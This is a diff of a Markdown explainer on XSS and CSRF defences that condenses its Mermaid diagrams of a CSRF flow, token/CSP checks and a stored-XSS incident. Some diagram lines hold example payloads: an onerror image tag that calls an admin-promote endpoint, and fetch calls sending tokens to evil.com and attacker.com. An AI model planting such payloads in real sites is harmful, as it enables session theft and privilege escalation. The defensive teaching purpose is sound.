@@ -16,36 +16,22 @@
 
 XSS and CSRF exploit different trust assumptions within the browser's execution model. XSS turns your own application origin against your users by executing hostile JavaScript; CSRF exploits the browser's implicit trust in stored session cookies to trick victims into executing unintended mutations.
 
+#### CSRF Flow: Ambient Cookie Authority
+
 ```mermaid
 flowchart TD
-    subgraph BrowserClient ["Victim's Web Browser (DOM & Storage)"]
-        DOM["HTML Document Parser (DOM)"]
-        CookieJar["Cookie Jar (Session Token: HttpOnly)"]
-        LocalStorage["Local / Session Storage (Bearer JWT)"]
-    end
+    EvilForm["evil.com Form: POST bank.com/transfer"] -->|"1. Auto-attaches Cookie"| WAF["Edge WAF & CSRF Guard"]
+    WAF -->|"2. Rejects: Missing X-CSRF-Token"| AppServer["Backend Engine"]
+```
 
-    subgraph HostileSite ["Hostile Third-Party Origin (evil.com)"]
-        EvilForm["Auto-Submitting HTML Form<br/>POST https://bank.com/transfer"]
-        XSSScript["Injected Script:<br/>fetch('https://evil.com/leak?k=' + token)"]
-    end
+#### XSS Flow: Script Injection & Exfiltration
 
-    subgraph TargetApp ["Legitimate Application (bank.com)"]
-        WAF["Edge WAF & Reverse Proxy"]
-        AppServer["Application Backend Engine"]
-        CSRFGuard["CSRF Token Validator (Synchronizer)"]
-        TemplateEngine["Context-Aware HTML Template Engine"]
-    end
-
-    %% CSRF Flow
-    EvilForm -->|"1. Cross-Site POST /transfer (Browser attaches Cookie Jar automatically)"| WAF
-    WAF --> CSRFGuard
-    CSRFGuard -->|"2. Reject: Missing X-CSRF-Token or Lax Cookie Withheld"| AppServer
-
-    %% XSS Flow
-    DOM -->|"3. Unescaped payload parsed as executable script"| XSSScript
-    XSSScript -->|"4. Exfiltrate LocalStorage (XSS Victory)"| EvilForm
-    XSSScript -.->|"Blocked by HttpOnly Flag"| CookieJar
-    TemplateEngine -->|"5. Context-aware HTML entity escaping (&lt;script&gt;)"| DOM
+```mermaid
+flowchart TD
+    Template["Template Engine<br/>(Context HTML Escaping)"] -->|"Safe Output"| DOM["Victim Browser DOM"]
+    DOM -->|"Unescaped Sink"| XSS["Injected Script<br/>fetch(evil.com?k=...)"]
+    XSS -->|"Steals Bearer JWT"| LocalStorage["LocalStorage"]
+    XSS -.->|"Blocked by HttpOnly"| CookieJar["HttpOnly Cookie Jar"]
 ```
 
 ### The Synchronizer Token & CSP Execution Lifecycle
@@ -54,26 +40,18 @@ To guarantee state mutations originate from genuine user interaction within your
 
 ```mermaid
 sequenceDiagram
-    autonumber
     participant Browser as User Browser
-    participant Gateway as Reverse Proxy / Gateway
-    participant SessionStore as Redis Session Store
-    participant Handler as Application Endpoint
+    participant GW as Proxy & Session
+    participant App as App Handler
 
-    Browser->>Gateway: GET /dashboard (Session Cookie Attached)
-    Gateway->>SessionStore: Fetch Session (User ID: 104)
-    Gateway->>Handler: Forward Request with Session Context
-    Note over Handler: Generate Cryptographic Nonce (CSP) + Synchronizer Token (CSRF)
-    Handler-->>Gateway: 200 OK + Header: Content-Security-Policy: script-src 'nonce-R4nd0m'<br/>Set-Cookie: __Host-csrf=TokenXYZ#59 · SameSite=Lax#59 · Secure<br/>HTML Body includes: <meta name="csrf-token" content="TokenXYZ">
-    Gateway-->>Browser: Render Page with Injected CSRF Token & CSP Nonce
-    
-    Note over Browser: User triggers balance transfer mutation
-    Browser->>Gateway: POST /api/transfer (Headers: Cookie + X-CSRF-Token: TokenXYZ)
-    Gateway->>Handler: Validate TokenXYZ matches Session CSRF Secret via constant-time comparison
-    alt Valid Token & Same-Origin
-        Handler-->>Browser: 200 OK (Transfer Processed Safely)
-    else Missing / Mismatched Token (CSRF Attempt)
-        Handler-->>Browser: 403 Forbidden (CSRF Validation Failed)
+    Browser->>GW: GET /dashboard (Session Cookie)
+    GW->>App: Forward (User 104) -> 200 OK + CSP + __Host-csrf
+    Browser->>GW: POST /api/transfer (Cookie + X-CSRF-Token)
+    GW->>App: Constant-time CSRF check
+    alt Valid Token
+        App-->>Browser: 200 OK (Transfer Processed)
+    else Missing / Mismatched
+        App-->>Browser: 403 Forbidden (CSRF Blocked)
     end
 ```
 
@@ -113,22 +91,17 @@ sequenceDiagram
 
 ```mermaid
 sequenceDiagram
-    autonumber
-    actor Attacker as Hostile Actor
-    participant AppServer as Customer Support Portal
-    participant DB as Postgres DB
-    participant AdminBrowser as Support Admin Browser
-    participant Exfil as Attacker C2 Server
+    actor Attacker as Attacker / C2
+    participant App as Support Portal & DB
+    participant Admin as Admin Browser
 
-    Attacker->>AppServer: POST /tickets (Body contains crafted Markdown comment)
-    Note over Attacker,AppServer: Payload: <img src=x onerror="fetch('/api/admin/promote',{method:'POST'}).then(...)">
-    AppServer->>DB: Stores raw comment verbatim in tickets table
-    AdminBrowser->>AppServer: GET /tickets/view/89211 (Admin reviews ticket)
-    AppServer-->>AdminBrowser: 200 OK (Rendered with unescaped {{ ticket.body | safe }})
-    Note over AdminBrowser: Browser parses <img>, triggers onerror event handler!
-    AdminBrowser->>AppServer: 1. In-Session POST /api/admin/promote (Grants Attacker Admin Rights)
-    AdminBrowser->>AppServer: 2. Stored Worm: Injects payload into next 50 pending tickets
-    AdminBrowser->>Exfil: 3. POST https://attacker.com/leak (Exfiltrates active JWT from sessionStorage)
+    Attacker->>App: POST /tickets (<img src=x onerror=...>)
+    Admin->>App: GET /tickets/view/89211
+    App-->>Admin: 200 OK (Unescaped ticket.body)
+    Note over Admin: Browser fires onerror JS payload!
+    Admin->>App: POST /api/admin/promote (Grants Admin)
+    Admin->>App: Re-injects worm into 50 open tickets
+    Admin->>Attacker: POST /leak (Exfiltrates sessionStorage JWT)
 ```
 
 #### What Happened & Root Cause
